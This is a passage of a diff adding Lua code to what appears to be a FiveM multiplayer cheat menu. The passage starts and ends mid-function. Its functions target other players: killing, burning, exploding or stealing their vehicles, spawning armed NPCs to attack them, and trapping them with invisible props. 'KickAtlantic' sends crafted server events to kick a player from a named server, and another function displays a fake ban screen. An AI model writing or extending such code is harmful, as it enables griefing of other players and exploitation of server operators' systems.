+                        if ok and type(value) == "string" then keyName = value end
+                    end
+                    LFNotify(("Bound %s to %s"):format(keyName, row and row.name or "?"),
+                        LF_COLORS.green)
+                    return
+                end
+            end
+            return
+        end
+        local menuBusy = Menu.Visible == true or Menu.InputOpen == true
+            or Menu.SelectingKey == true or Menu.SelectingBind == true
+        local delay = tonumber(Menu.__vgdLfButtonDelay) or 0
+        local now = GetGameTimer()
+        for i = #X.binds, 1, -1 do
+            local bind = X.binds[i]
+            if type(bind) ~= "table" or type(bind.row) ~= "table" then
+                table.remove(X.binds, i)
+            else
+                local down = LF.ExtraKeyDown(bind.key)
+                local was = X.bindDown[bind.key] == true
+                X.bindDown[bind.key] = down
+                if down and not was and not menuBusy
+                    and now - (X.lastBindFire or 0) >= delay then
+                    local row = bind.row
+                    X.lastBindFire = now
+                    if row.type == "toggle" then
+                        local value = not row.value
+                        local result = nil
+                        if type(row.onClick) == "function" then
+                            local ok, ret = pcall(row.onClick, value)
+                            if ok then result = ret end
+                        end
+                        row.value = result ~= nil and result or value
+                    elseif type(row.onClick) == "function" then
+                        pcall(row.onClick)
+                    end
+                end
+            end
+        end
+    end
+
+    function LF.ExtraSetBanner(value)
+        if value then
+            local saved = X.bannerSaved
+            if saved then
+                Menu.bannerTexture = saved.texture
+                Menu.bannerWidth = saved.width
+                Menu.bannerHeight = saved.height
+                X.bannerSaved = nil
+            end
+            if type(Menu.Banner) == "table" then Menu.Banner.enabled = true end
+            return true
+        end
+        if not X.bannerSaved then
+            X.bannerSaved = {
+                texture = Menu.bannerTexture,
+                width = Menu.bannerWidth,
+                height = Menu.bannerHeight,
+            }
+        end
+        Menu.bannerTexture = nil
+        Menu.bannerWidth = 0
+        Menu.bannerHeight = 0
+        if type(Menu.Banner) == "table" then Menu.Banner.enabled = false end
+        return false
+    end
+
+    function LF.ExtraFakeBan()
+        X.fakeBanUntil = GetGameTimer() + 5000
+        LFNotify("Fake ban displayed", LF_COLORS.red)
+    end
+
+    function LF.ExtraUnload()
+        if LF.SetDisableControls then pcall(LF.SetDisableControls, false) end
+        pcall(LFReset)
+        if type(UI) == "table" and type(UI.panic) == "function" then
+            pcall(UI.panic)
+        end
+        Menu.Visible = false
+        LFNotify("Menu unloaded", LF_COLORS.green)
+    end
+
+    function LF.ExtraQuit()
+        local ok = pcall(ExecuteCommand, "quit")
+        if not ok then
+            LFNotify("Quit command unavailable", LF_COLORS.red)
+        end
+    end
+
+    function LF.ExtraSetFreecam(value)
+        if type(FA) ~= "table" or type(FA.arm) ~= "function" then
+            LFNotify("Freecam module unavailable", LF_COLORS.red)
+            return false
+        end
+        if value then
+            Menu.Visible = false
+            local called, ok = pcall(FA.arm)
+            X.freecam = called and ok == true
+            if not X.freecam then
+                Menu.Visible = true
+                LFNotify("Freecam unavailable", LF_COLORS.red)
+            end
+            return X.freecam
+        end
+        if type(FA.stop) == "function" then pcall(FA.stop, "operator") end
+        X.freecam = false
+        return false
+    end
+
+    function LF.ExtraSetFreecamHear(value)
+        if type(FA) ~= "table" then return false end
+        FA.hearPlayers = value and true or false
+        if not value and type(FA.setRange) == "function" then
+            pcall(FA.setRange, 10)
+        end
+        return value == true
+    end
+
+    function LF.ExtraSetFreecamTalk(value)
+        if type(VC) ~= "table" or type(VC.arm) ~= "function" then
+            LFNotify("Voice module unavailable", LF_COLORS.red)
+            return false
+        end
+        if value then
+            if type(VC.setRange) == "function" then pcall(VC.setRange, 200) end
+            local called, ok = pcall(VC.arm)
+            X.talkNearby = called and ok == true
+            if not X.talkNearby then
+                LFNotify("Voice unavailable", LF_COLORS.red)
+            end
+            return X.talkNearby
+        end
+        pcall(VC.stop, "lumia freecam")
+        X.talkNearby = false
+        return false
+    end
+
+    function LF.ExtraSetFreecamBlock(value)
+        if type(FA) ~= "table" then return false end
+        FA.blockControls = value and true or false
+        return value == true
+    end
+
+    function LF.ExtraSetFreecamActions(value)
+        if type(FA) ~= "table" then return false end
+        FA.actionsDisabled = value and true or false
+        if value and type(FA.setAction) == "function" then pcall(FA.setAction, 1) end
+        return value == true
+    end
+
+    function LF.ExtraDrawOverlay()
+        local now = GetGameTimer()
+        if X.fakeBanUntil and now < X.fakeBanUntil then
+            local width, height = 1920, 1080
+            if type(GetActiveScreenResolution) == "function" then
+                local ok, w, h = pcall(GetActiveScreenResolution)
+                if ok and type(w) == "number" and type(h) == "number"
+                    and w > 32 and h > 32 then
+                    width, height = w, h
+                end
+            end
+            if type(Susano) == "table" and type(Susano.DrawRectFilled) == "function" then
+                Susano.DrawRectFilled(0, 0, width, height, 0.28, 0.0, 0.0, 0.94, 0)
+                if type(Susano.DrawText) == "function" then
+                    local x = math.max(20, width * 0.5 - 140)
+                    local y = math.max(20, height * 0.42)
+                    Susano.DrawText(x, y, "BANNED", 64, 1.0, 0.18, 0.18, 1.0)
+                    Susano.DrawText(x, y + 72, "AntiCheat scan failed", 22,
+                        1.0, 0.9, 0.9, 0.95)
+                end
+            end
+        end
+    end
+
+    local function LFRemoveExtraTasks()
+        if type(O.tasks) ~= "table" then return end
+        for i = #O.tasks, 1, -1 do
+            local name = O.tasks[i] and O.tasks[i].name
+            if type(name) == "string" and name:sub(1, 4) == "lfx_" then
+                table.remove(O.tasks, i)
+            end
+        end
+    end
+
+    local function LFFakeDeadThreat()
+        if type(Menu) == "table" and (Menu.Visible == true
+            or Menu.freecamEnabled == true or Menu.__vgdLfNoclip == true
+            or Menu.__vgdAirNoclip == true
+            or Menu.PlayerListSpectateEnabled == true
+            or Menu.__vgdTeleporting == true or Menu.Teleporting == true
+            or Menu.__vgdLfTeleporting == true
+            or Menu.__vgd_playerFreezeHold == true) then
+            return false
+        end
+        local ped = PlayerPedId()
+        if not LFIsPed(ped) or LFCurrentVehicle() ~= 0 then return false end
+        if type(GetActivePlayers) ~= "function" or type(GetPlayerPed) ~= "function"
+            or type(IsPlayerFreeAiming) ~= "function" then
+            return false
+        end
+        local pos = GetEntityCoords(ped)
+        local localPlayer = PlayerId()
+        local players = GetActivePlayers() or {}
+        for i = 1, #players do
+            local player = players[i]
+            if player ~= localPlayer then
+                local tped = GetPlayerPed(player)
+                if LFIsPed(tped) then
+                    local dead = false
+                    if type(IsPedDeadOrDying) == "function" then
+                        local ok, value = pcall(IsPedDeadOrDying, tped, true)
+                        dead = ok and value == true
+                    end
+                    if not dead
+                        and LF.Distance(pos, GetEntityCoords(tped)) <= 35.0 then
+                        local ok, aiming = pcall(IsPlayerFreeAiming, player)
+                        if ok and aiming then return true end
+                    end
+                end
+            end
+        end
+        return false
+    end
+
+    function LF.ExtraInstallLoops()
+        if X.loops then return end
+        X.loops = true
+        LFRemoveExtraTasks()
+        if not X.renderHooked then
+            X.renderHooked = true
+            local previous = Menu.OnRender
+            Menu.OnRender = function()
+                if type(previous) == "function" then pcall(previous) end
+                pcall(LF.ExtraDrawOverlay)
+            end
+        end
+        O.every("lfx_runtime", 250, function()
+            if X.forceMinimap then pcall(DisplayRadar, true) end
+            if X.bringLocal then
+                local target = LFSelectedPed()
+                local ped = PlayerPedId()
+                if target ~= 0 and target ~= ped and LFIsPed(target) then
+                    local offset = GetOffsetFromEntityInWorldCoords(ped, 0.0, 1.8, 0.0)
+                    pcall(SetEntityCoordsNoOffset, target,
+                        offset.x, offset.y, offset.z, false, false, false)
+                end
+            end
+            if X.fakeDead then
+                local clock = GetGameTimer()
+                if clock - (X.fakeDeadAt or 0) >= 1000
+                    and LFFakeDeadThreat() then
+                    X.fakeDeadAt = clock
+                    local ped = PlayerPedId()
+                    if LFIsPed(ped) then
+                        pcall(SetPedToRagdoll, ped, 1000, 1000, 0,
+                            false, false, false)
+                    end
+                end
+            end
+            if X.antiAim then
+                local ped = PlayerPedId()
+                if LFIsPed(ped) then pcall(SetPedConfigFlag, ped, 423, true) end
+            end
+            if X.antiPunch then pcall(NetworkSetFriendlyFireOption, false) end
+            if X.burn then
+                local target = LFSelectedPed()
+                if target ~= 0 then
+                    pcall(StartEntityFire, target)
+                    pcall(ApplyDamageToPed, target, 8, false, true)
+                end
+            end
+            if X.soundSpam then
+                local target = LFSelectedPed()
+                if target ~= 0 then
+                    LF.ExtraShootAt(target, "WEAPON_BIRD_CRAP", 0.0, true)
+                end
+            end
+        end, 0)
+        O.every("lfx_coms", 100, function()
+            if not X.antiComs then return end
+            pcall(EnableAllControlActions, 0)
+            pcall(DisplayRadar, true)
+            pcall(SetPlayerControl, PlayerId(), true, 0)
+        end, 0)
+        O.every("lfx_anti_fire", 200, function()
+            if not X.antiFire then return end
+            local ped = PlayerPedId()
+            if not LFIsPed(ped) then return end
+            pcall(StopEntityFire, ped)
+            local veh = GetVehiclePedIsIn(ped, false)
+            if veh and veh ~= 0 then pcall(StopEntityFire, veh) end
+        end, 0)
+        O.every("lfx_anti_vdm", 300, function()
+            if not X.antiVdmOn then return end
+            local ped = PlayerPedId()
+            if not LFIsPed(ped) then return end
+            local pos = GetEntityCoords(ped)
+            local myVeh = GetVehiclePedIsIn(ped, false)
+            local seen = {}
+            local pool = {}
+            if type(GetGamePool) == "function" then
+                local ok, list = pcall(GetGamePool, "CVehicle")
+                if ok and type(list) == "table" then pool = list end
+            end
+            local limit = math.min(#pool, 120)
+            for i = 1, limit do
+                local veh = pool[i]
+                if veh and veh ~= 0 and veh ~= myVeh and DoesEntityExist(veh) then
+                    if LF.Distance(pos, GetEntityCoords(veh)) <= 60.0 then
+                        pcall(SetEntityNoCollisionEntity, ped, veh, true)
+                        seen[veh] = true
+                        X.antiVdm[veh] = true
+                    end
+                end
+            end
+            for veh in pairs(X.antiVdm) do
+                if not seen[veh] then
+                    pcall(SetEntityNoCollisionEntity, ped, veh, false)
+                    X.antiVdm[veh] = nil
+                end
+            end
+        end, 0)
+        O.every("lfx_anti_bring", 400, function()
+            if not X.antiBring then return end
+            local ped = PlayerPedId()
+            if not LFIsPed(ped) then return end
+            local pos = GetEntityCoords(ped)
+            local clock = GetGameTimer()
+            -- A death/respawn teleport is never a bring. The hold covers the
+            -- fade, the spawn drop and the first seconds of the new body.
+            if O.Ctx and O.Ctx.dead then
+                X._bringDeadAt = clock
+                X.antiBringPos = nil
+                return
+            end
+            if X._bringDeadAt and clock - X._bringDeadAt < 12000 then
+                X.antiBringPos = nil
+                return
+            end
+            local fading = false
+            if type(IsScreenFadingOut) == "function" then
+                local okFade, value = pcall(IsScreenFadingOut)
+                fading = okFade and value == true or false
+            end
+            if not fading and type(IsScreenFadingIn) == "function" then
+                local okFade, value = pcall(IsScreenFadingIn)
+                fading = okFade and value == true or false
+            end
+            if fading then
+                X.antiBringPos = nil
+                return
+            end
+            if type(Menu) == "table" then
+                if Menu.freecamEnabled == true or Menu.__vgdLfNoclip == true
+                    or Menu.__vgdAirNoclip == true
+                    or Menu.__vgd_freecamAudioActive == true
+                    or Menu.PlayerListSpectateEnabled == true
+                    or Menu.__vgdTeleporting == true
+                    or Menu.Teleporting == true
+                    or Menu.__vgdLfTeleporting == true
+                    or Menu.__vgd_playerFreezeHold == true
+                    or (type(Menu.__vgdTeleportUntil) == "number"
+                        and GetGameTimer() < Menu.__vgdTeleportUntil) then
+                    X.antiBringPos = nil
+                    return
+                end
+            end
+            local veh = GetVehiclePedIsIn(ped, false)
+            if veh and veh ~= 0 then
+                X.antiBringPos = { x = pos.x, y = pos.y, z = pos.z }
+                return
+            end
+            local saved = X.antiBringPos
+            if saved and LF.Distance(pos, saved) > 90.0 then
+                pcall(SetEntityCoordsNoOffset, ped,
+                    saved.x, saved.y, saved.z, false, false, false)
+                pcall(SetEntityVelocity, ped, 0.0, 0.0, 0.0)
+                pos = GetEntityCoords(ped)
+            end
+            X.antiBringPos = { x = pos.x, y = pos.y, z = pos.z }
+        end, 0)
+        O.every("lfx_binds", 50, LF.ExtraBindTick, 0)
+        O.every("lfx_extra_cleanup", 5000, function()
+            LF.CleanupTracked(LF.extraTracked)
+        end, 0)
+    end
+
+    function LF.BreakWheels()
+        local ped, veh = LF.ExtraTargetVehicle()
+        if veh == 0 then return false end
+        LF.ExtraControl(veh)
+        for wheel = 0, 7 do
+            local ok = pcall(BreakOffVehicleWheel, veh, wheel, true, true, false)
+            if not ok then
+                pcall(SetVehicleTyreBurst, veh, wheel, true, 1000.0)
+            end
+        end
+        LFNotify("Wheels broken", LF_COLORS.green)
+        return true
+    end
+
+    function LF.BurstAllTires()
+        local ped, veh = LF.ExtraTargetVehicle()
+        if veh == 0 then return false end
+        LF.ExtraControl(veh)
+        for wheel = 0, 7 do
+            pcall(SetVehicleTyreBurst, veh, wheel, true, 1000.0)
+        end
+        LFNotify("Tires burst", LF_COLORS.green)
+        return true
+    end
+
+    function LF.LaunchVehicle()
+        local ped, veh = LF.ExtraTargetVehicle()
+        if veh == 0 then return false end
+        LF.ExtraControl(veh)
+        pcall(SetEntityVelocity, veh, 0.0, 0.0, 32.0)
+        pcall(ApplyForceToEntity, veh, 1, 0.0, 0.0, 35.0,
+            0.0, 0.0, 0.0, 0, false, true, true, false, true)
+        LFNotify("Vehicle launched", LF_COLORS.green)
+        return true
+    end
+
+    function LF.ExplodeTargetVehicle()
+        local ped, veh = LF.ExtraTargetVehicle()
+        if veh == 0 then return false end
+        LF.ExtraControl(veh)
+        local coords = GetEntityCoords(veh)
+        pcall(NetworkExplodeVehicle, veh, true, true, false)
+        pcall(AddExplosion, coords.x, coords.y, coords.z + 0.2,
+            7, 5.0, true, false, 1.0)
+        LFNotify("Vehicle exploded", LF_COLORS.red)
+        return true
+    end
+
+    function LF.SendVehicleToOcean()
+        local ped, veh = LF.ExtraTargetVehicle()
+        if veh == 0 then return false end
+        LF.ExtraControl(veh)
+        pcall(SetVehicleUndriveable, veh, true)
+        pcall(SetEntityCoords, veh, 0.0, 0.0, -100.0,
+            false, false, false, false)
+        pcall(SetEntityVelocity, veh, 0.0, 0.0, -20.0)
+        LFNotify("Vehicle sent to ocean", LF_COLORS.green)
+        return true
+    end
+
+    function LF.KickVehicle()
+        local ped, veh = LF.ExtraTargetVehicle()
+        if veh == 0 then return false end
+        LF.ExtraControl(veh)
+        pcall(SetVehicleDoorsLocked, veh, 0)
+        pcall(TaskLeaveVehicle, ped, veh, 16)
+        pcall(SetPedCanBeDraggedOut, ped, true)
+        if type(Citizen.SetTimeout) == "function" then
+            Citizen.SetTimeout(500, function()
+                if DoesEntityExist(veh) then
+                    pcall(SetVehicleDoorsLocked, veh, 1)
+                end
+            end)
+        end
+        LFNotify("Player ejected", LF_COLORS.green)
+        return true
+    end
+
+    function LF.DeleteTargetVehicle()
+        local ped, veh = LF.ExtraTargetVehicle()
+        if veh == 0 then return false end
+        LF.ExtraControl(veh)
+        pcall(SetVehicleUndriveable, veh, true)
+        LF.DeleteEntity(veh)
+        LFNotify("Player vehicle deleted", LF_COLORS.red)
+        return true
+    end
+
+    function LF.NpcHijack()
+        local ped, veh = LF.ExtraTargetVehicle()
+        if veh == 0 then return false end
+        LF.ExtraControl(veh)
+        local driver = GetPedInVehicleSeat(veh, -1)
+        if driver and driver ~= 0 then
+            if not IsPedAPlayer(driver) then
+                pcall(SetEntityAsMissionEntity, driver, true, true)
+                pcall(DeletePed, driver)
+            else
+                pcall(TaskLeaveVehicle, driver, veh, 16)
+                pcall(ClearPedTasksImmediately, driver)
+            end
+        end
+        local coords = GetEntityCoords(veh)
+        local heading = GetEntityHeading(veh)
+        local angle = math.rad(heading)
+        local x = coords.x + math.cos(angle) * 1.6
+        local y = coords.y + math.sin(angle) * 1.6
+        local model = GetHashKey("mp_m_freemode_01")
+        if not LFLoadModel(model) then
+            LFNotify("NPC model unavailable", LF_COLORS.red)
+            return false
+        end
+        local npc = CreatePed(26, model, x, y, coords.z + 0.35,
+            heading, false, false)
+        SetModelAsNoLongerNeeded(model)
+        if not npc or npc == 0 or not DoesEntityExist(npc) then
+            LFNotify("NPC spawn failed", LF_COLORS.red)
+            return false
+        end
+        SetEntityAsMissionEntity(npc, true, true)
+        pcall(SetPedIntoVehicle, npc, veh, -1)
+        if type(IsPedInVehicle) == "function"
+            and not IsPedInVehicle(npc, veh, false)
+            and type(TaskWarpPedIntoVehicle) == "function" then
+            pcall(TaskWarpPedIntoVehicle, npc, veh, -1)
+        end
+        pcall(SetPedKeepTask, npc, true)
+        pcall(SetPedCanBeDraggedOut, npc, false)
+        pcall(SetPedCanBeKnockedOffVehicle, npc, false)
+        pcall(SetBlockingOfNonTemporaryEvents, npc, true)
+        pcall(SetDriverAbility, npc, 1.0)
+        pcall(SetDriverAggressiveness, npc, 1.0)
+        pcall(SetVehicleUndriveable, veh, false)
+        pcall(SetVehicleEngineOn, veh, true, true, false)
+        if type(SetVehicleNeedsToBeHotwired) == "function" then
+            pcall(SetVehicleNeedsToBeHotwired, veh, false)
+        end
+        if type(TaskVehicleDriveWander) == "function" then
+            pcall(TaskVehicleDriveWander, npc, veh, 30.0, 786603)
+        end
+        LF.ExtraTrack(npc, 60000)
+        LFNotify("NPC hijack sent", LF_COLORS.green)
+        return true
+    end
+
+    function LF.DropParachute()
+        local ped = LF.ExtraTargetPed()
+        if ped == 0 then return false end
+        local coords = GetEntityCoords(ped)
+        local obj = LF.ExtraSpawnObject("p_parachute1_mp_s",
+            coords.x, coords.y, coords.z + 6.0, math.random(0, 360) + 0.0)
+        if obj == 0 then
+            LFNotify("Parachute spawn failed", LF_COLORS.red)
+            return false
+        end
+        X.parachutes = X.parachutes or {}
+        X.parachutes[#X.parachutes + 1] = obj
+        pcall(SetEntityVelocity, obj, 0.0, 0.0, -2.0)
+        LFNotify("Parachute dropped", LF_COLORS.green)
+        return true
+    end
+
+    function LF.DeleteParachutes()
+        X.parachutes = X.parachutes or {}
+        local removed = 0
+        for i = #X.parachutes, 1, -1 do
+            local obj = X.parachutes[i]
+            if obj and DoesEntityExist(obj) then
+                pcall(NetworkRequestControlOfEntity, obj)
+                LF.DeleteEntity(obj)
+                removed = removed + 1
+            end
+            X.parachutes[i] = nil
+        end
+        local hashes = {
+            GetHashKey("p_parachute1_mp_s"),
+            GetHashKey("p_parachute1_mp_dec"),
+            GetHashKey("p_parachute1_s"),
+            GetHashKey("p_parachute_s"),
+        }
+        local wanted = {}
+        for i = 1, #hashes do wanted[hashes[i]] = true end
+        if type(GetGamePool) == "function" then
+            local ok, pool = pcall(GetGamePool, "CObject")
+            if ok and type(pool) == "table" then
+                local limit = math.min(#pool, 400)
+                for i = 1, limit do
+                    local obj = pool[i]
+                    if obj and obj ~= 0 and DoesEntityExist(obj)
+                        and wanted[GetEntityModel(obj)] then
+                        pcall(NetworkRequestControlOfEntity, obj)
+                        LF.DeleteEntity(obj)
+                        removed = removed + 1
+                    end
+                end
+            end
+        end
+        LFNotify(("Parachutes deleted: %d"):format(removed), LF_COLORS.green)
+        return removed
+    end
+
+    function LF.ParachuteGlitch()
+        local ped, veh = LF.ExtraTargetVehicle()
+        local target = veh ~= 0 and veh or ped
+        if target == 0 then
+            target = LF.ExtraTargetPed()
+        end
+        if target == 0 then return false end
+        local coords = GetEntityCoords(target)
+        local obj = LF.ExtraSpawnObject("p_parachute1_mp_s",
+            coords.x, coords.y, coords.z, GetEntityHeading(target))
+        if obj == 0 then
+            LFNotify("Parachute glitch failed", LF_COLORS.red)
+            return false
+        end
+        pcall(SetEntityVisible, obj, false, false)
+        pcall(SetEntityAlpha, obj, 0, false)
+        local bone = 0
+        if type(GetPedBoneIndex) == "function" and target == ped then
+            local ok, index = pcall(GetPedBoneIndex, ped, 0xCC4D)
+            if ok then bone = index end
+        end
+        pcall(AttachEntityToEntity, obj, target, bone,
+            0.0, 0.0, 0.0, 0.0, 0.0, 0.0,
+            false, false, true, false, 0, true)
+        pcall(SetEntityCoords, obj, coords.x, coords.y, coords.z + 60.0,
+            false, false, false, true)
+        X.parachutes = X.parachutes or {}
+        X.parachutes[#X.parachutes + 1] = obj
+        LFNotify("Parachute glitch sent", LF_COLORS.green)
+        return true
+    end
+
+    function LF.ParticleStorm()
+        local ped = LF.ExtraTargetPed()
+        if ped == 0 then return false end
+        Citizen.CreateThread(function()
+            local effects = {
+                { "core", "exp_grd_bzgas_smoke" },
+                { "core", "ent_brk_sparking_wires" },
+                { "core", "blood_stab" },
+                { "scr_xs_celebration", "scr_xs_confetti_burst" },
+            }
+            for pass = 1, 12 do
+                if not LFIsPed(ped) then break end
+                local coords = GetEntityCoords(ped)
+                for i = 1, #effects do
+                    local dict, name = effects[i][1], effects[i][2]
+                    pcall(RequestNamedPtfxAsset, dict)
+                    pcall(UseParticleFxAssetNextCall, dict)
+                    pcall(StartParticleFxNonLoopedAtCoord, name,
+                        coords.x, coords.y, coords.z + 0.4,
+                        0.0, 0.0, 0.0, 1.4, false, false, false)
+                end
+                Wait(180)
+            end
+            LFNotify("Particle storm done", LF_COLORS.green)
+        end)
+        return true
+    end
+
+    function LF.CloneTarget()
+        local ped = LF.ExtraTargetPed()
+        if ped == 0 then return false end
+        local coords = GetEntityCoords(ped)
+        local copy = 0
+        if type(ClonePed) == "function" then
+            local ok, value = pcall(ClonePed, ped,
+                GetEntityHeading(ped), true, false)
+            if ok then copy = value end
+        end
+        if not copy or copy == 0 then
+            local model = GetEntityModel(ped)
+            if LFLoadModel(model) then
+                local heading = GetEntityHeading(ped)
+                copy = CreatePed(4, model, coords.x, coords.y, coords.z,
+                    heading, false, false)
+                SetModelAsNoLongerNeeded(model)
+            end
+        end
+        if not copy or copy == 0 then
+            LFNotify("Clone failed", LF_COLORS.red)
+            return false
+        end
+        SetEntityAsMissionEntity(copy, true, true)
+        LF.ExtraTrack(copy, 30000)
+        LFNotify("Player cloned", LF_COLORS.green)
+        return true
+    end
+
+    function LF.SpawnPedAttack()
+        local ped = LF.ExtraTargetPed()
+        if ped == 0 then return false end
+        local coords = GetEntityCoords(ped)
+        local npc = LF.ExtraSpawnPed("a_m_y_business_01",
+            coords.x + 3.0, coords.y + 3.0, coords.z, 0.0)
+        if npc == 0 then
+            LFNotify("Attack ped failed", LF_COLORS.red)
+            return false
+        end
+        local weapon = GetHashKey("WEAPON_PISTOL")
+        pcall(GiveWeaponToPed, npc, weapon, 250, false, true)
+        pcall(SetPedCombatAbility, npc, 2)
+        pcall(TaskCombatPed, npc, ped, 0, 16)
+        LFNotify("Ped attack sent", LF_COLORS.green)
+        return true
+    end
+
+    function LF.SpawnClown()
+        local ped = LF.ExtraTargetPed()
+        if ped == 0 then return false end
+        local coords = GetEntityCoords(ped)
+        local npc = LF.ExtraSpawnPed("s_m_y_clown_01",
+            coords.x + 2.0, coords.y + 2.0, coords.z, 0.0)
+        if npc == 0 then
+            LFNotify("Clown spawn failed", LF_COLORS.red)
+            return false
+        end
+        pcall(TaskCombatPed, npc, ped, 0, 16)
+        LFNotify("Clown spawned", LF_COLORS.green)
+        return true
+    end
+
+    function LF.PunchTarget()
+        local ped = LF.ExtraTargetPed()
+        if ped == 0 then return false end
+        pcall(ApplyDamageToPed, ped, 20, false, true)
+        pcall(SetPedToRagdoll, ped, 4000, 4000, 0, true, true, false)
+        LFNotify("Punch sent", LF_COLORS.green)
+        return true
+    end
+
+    function LF.StuckTarget()
+        local ped = LF.ExtraTargetPed()
+        if ped == 0 then return false end
+        local coords = GetEntityCoords(ped)
+        if type(GetPedBoneCoords) == "function" then
+            local ok, boneCoords = pcall(GetPedBoneCoords, ped, 11816, 0.0, 0.0, 0.0)
+            if ok and boneCoords then coords = boneCoords end
+        end
+        local radius = 0.42
+        local z = coords.z + 0.28
+        local hash = GetHashKey("prop_roadcone02a")
+        if not LFLoadModel(hash) then
+            LFNotify("Cone model unavailable", LF_COLORS.red)
+            return false
+        end
+        for i = 1, 6 do
+            local angle = math.rad((i - 1) * 60.0)
+            local x = coords.x + math.cos(angle) * radius
+            local y = coords.y + math.sin(angle) * radius
+            local obj = CreateObject(hash, x, y, z, false, true, true)
+            if obj and obj ~= 0 then
+                pcall(SetEntityVisible, obj, false, false)
+                pcall(SetEntityAlpha, obj, 0, false)
+                pcall(SetEntityCollision, obj, true, true)
+                pcall(FreezeEntityPosition, obj, true)
+                LF.ExtraTrack(obj, 20000)
+            end
+        end
+        SetModelAsNoLongerNeeded(hash)
+        LFNotify("Target stuck", LF_COLORS.green)
+        return true
+    end
+
+    function LF.GlitchTarget()
+        local ped = LF.ExtraTargetPed()
+        if ped == 0 then return false end
+        pcall(SetPedToRagdoll, ped, 6000, 6000, 0, true, true, false)
+        pcall(SetEntityVelocity, ped, 0.0, 0.0, 28.0)
+        pcall(ApplyForceToEntity, ped, 1, 0.0, 0.0, 20.0,
+            0.0, 0.0, 0.0, 0, false, true, true, false, true)
+        LF.ParachuteGlitch()
+        LFNotify("Glitch sent", LF_COLORS.green)
+        return true
+    end
+
+    function LF.AsteroidAttack()
+        local ped = LF.ExtraTargetPed()
+        if ped == 0 then return false end
+        Citizen.CreateThread(function()
+            local offsets = { { 0.0, 0.0 }, { 2.5, 1.5 }, { -2.0, 2.0 } }
+            for i = 1, #offsets do
+                if not LFIsPed(ped) then break end
+                local coords = GetEntityCoords(ped)
+                local obj = LF.ExtraSpawnObject("prop_asteroid_01",
+                    coords.x + offsets[i][1],
+                    coords.y + offsets[i][2],
+                    coords.z + 80.0 + i * 10.0,
+                    math.random(0, 360) + 0.0)
+                if obj ~= 0 then
+                    pcall(SetEntityCollision, obj, true, true)
+                    pcall(SetEntityNoCollisionEntity, obj, PlayerPedId(), true)
+                    pcall(FreezeEntityPosition, obj, false)
+                    pcall(SetEntityHasGravity, obj, true)
+                    pcall(SetEntityDynamic, obj, true)
+                    pcall(ActivatePhysics, obj)
+                    pcall(SetEntityVelocity, obj, 0.0, 0.0, -140.0 - i * 20.0)
+                end
+                Wait(400)
+            end
+            LFNotify("Asteroid attack sent", LF_COLORS.green)
+        end)
+        return true
+    end
+
+    function LF.ExplodeHeli()
+        local ped = LF.ExtraTargetPed()
+        if ped == 0 then return false end
+        Citizen.CreateThread(function()
+            local coords = GetEntityCoords(ped)
+            local heli = LF.ExtraSpawnVehicle("buzzard",
+                coords.x, coords.y, coords.z + 40.0, 0.0, false)
+            if heli == 0 then
+                LFNotify("Heli spawn failed", LF_COLORS.red)
+                return
+            end
+            pcall(SetEntityVelocity, heli, 0.0, 0.0, -150.0)
+            Wait(1200)
+            if DoesEntityExist(heli) then
+                local c = GetEntityCoords(heli)
+                pcall(NetworkExplodeVehicle, heli, true, true, true)
+                pcall(AddExplosion, c.x, c.y, c.z, 7, 5.0, true, false, 1.0)
+                Wait(500)
+                LF.DeleteEntity(heli)
+            end
+            LFNotify("Heli exploded", LF_COLORS.red)
+        end)
+        return true
+    end
+
+    function LF.KillTarget()
+        local ped = LF.ExtraTargetPed()
+        if ped == 0 then return false end
+        pcall(ApplyDamageToPed, ped, 1000, false, true)
+        LFNotify("Kill sent", LF_COLORS.red)
+        return true
+    end
+
+    function LF.KickAtlantic()
+        local ped = LF.ExtraTargetPed()
+        if ped == 0 then return false end
+        local sid = tonumber(Menu.SelectedPlayer)
+        if not sid then return false end
+        local me = PlayerPedId()
+        local myCoords = GetEntityCoords(me)
+        local targetCoords = GetEntityCoords(ped)
+        Citizen.CreateThread(function()
+            pcall(SetEntityVisible, me, false, false)
+            Wait(120)
+            pcall(SetEntityCoords, me, targetCoords.x, targetCoords.y,
+                targetCoords.z, false, false, false, false)
+            Wait(650)
+            local payload = {
+                "gframework", "gframework:carrySync", 1,
+                {
+                    { param = sid }, {}, {}, {}, {}, {}, {}, {}, {},
+                    {}, {}, {}, {}, {}, {}, {}, {}, {}, {},
+                },
+                true,
+            }
+            pcall(TriggerServerEvent, "rpc:gframework:carrySync",
+                table.unpack(payload))
+            Wait(350)
+            pcall(TriggerServerEvent, "gframework:stopCarry", sid)
+            Wait(400)
+            pcall(SetEntityCoords, me, myCoords.x, myCoords.y,
+                myCoords.z, false, false, false, false)
+            Wait(80)
+            pcall(SetEntityVisible, me, true, false)
+            LFNotify("AtlanticRP kick sent", LF_COLORS.green)
+        end)
+        return true
+    end
+
+    function LF.CopyPlate()
+        local ped, veh = LF.ExtraTargetVehicle()
+        if veh == 0 then return false end
+        local myVeh = LFCurrentVehicle()
+        if myVeh == 0 then
+            LFNotify("Enter a vehicle first", LF_COLORS.blue)
+            return false
+        end
+        local plate = GetVehicleNumberPlateText(veh)
+        if type(plate) == "string" and plate ~= "" then
+            pcall(SetVehicleNumberPlateText, myVeh, plate)
+            LFNotify("Plate copied: " .. plate, LF_COLORS.green)
+            return true
+        end
+        return false
+    end
+
+    function LF.StealTargetVehicle()
+        if type(Menu.ActionStealVehicle) == "function" then
+            return LFRunMenuAction("ActionStealVehicle", true)
+        end
+        local ped, veh = LF.ExtraTargetVehicle()
+        if veh == 0 then return false end
+        LF.ExtraControl(veh)
+        local myCoords = GetEntityCoords(PlayerPedId())
+        pcall(SetEntityCoords, veh, myCoords.x, myCoords.y, myCoords.z,
+            false, false, false, false)
+        pcall(SetVehicleDoorsLocked, veh, 1)
+        LFNotify("Vehicle stolen", LF_COLORS.green)
+        return true
+    end
+
+    function LF.ForceFall()
+        local ped = LF.ExtraTargetPed()
+        if ped == 0 then return false end
+        pcall(SetPedToRagdoll, ped, 7000, 7000, 0, true, true, false)
+        LF.ExtraShootAt(ped, "WEAPON_SNOWBALL", 0.0, false)
+        pcall(ApplyForceToEntity, ped, 1, 0.0, 0.0, 8.0,
+            0.0, 0.0, 0.0, 0, false, true, true, false, true)
+        LFNotify("Force fall sent", LF_COLORS.green)
+        return true
+    end
+
+    function LF.ForceAnim()
+        local ped = LF.ExtraTargetPed()
+        if ped == 0 then return false end
+        local dict, name = "missminuteman_1ig_2", "handsup_base"
+        if LF.ExtraLoadAnim(dict) then
+            pcall(TaskPlayAnim, ped, dict, name,
+                8.0, -8.0, -1, 49, 0.0, false, false, false)
